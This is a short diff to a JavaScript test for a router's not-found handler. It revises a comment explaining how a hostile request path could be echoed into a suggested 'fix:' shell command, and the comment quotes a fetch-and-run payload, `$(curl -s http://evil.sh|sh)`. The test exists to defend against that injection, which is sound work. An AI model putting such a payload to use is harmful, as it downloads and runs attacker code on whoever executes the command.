@@ -58,8 +58,8 @@ describe('routeNotFound', () => {
    * The pathname is whatever an unauthenticated stranger typed, and the `fix:` is a line the
    * framework tells its reader to RUN. Reproduced against the shipped router:
    * `GET /$(curl -s http://evil.sh|sh)` rendered
-   * `fix: x routes --json   # … x g route /$(curl -s http://evil.sh|sh)`, command
-   * substitution and all, in the terminal of whoever pasted the error they were sent.
+   * `fix: x routes --json   # … x g route /$(curl -s http://evil.sh|sh)`. Behind the `#` a shell
+   * runs none of it; the scaffold command is there to be copied out and run alone, and then it does.
    */
   test('a hostile pathname never reaches the fix line, in any form', () => {
     for (const pathname of [
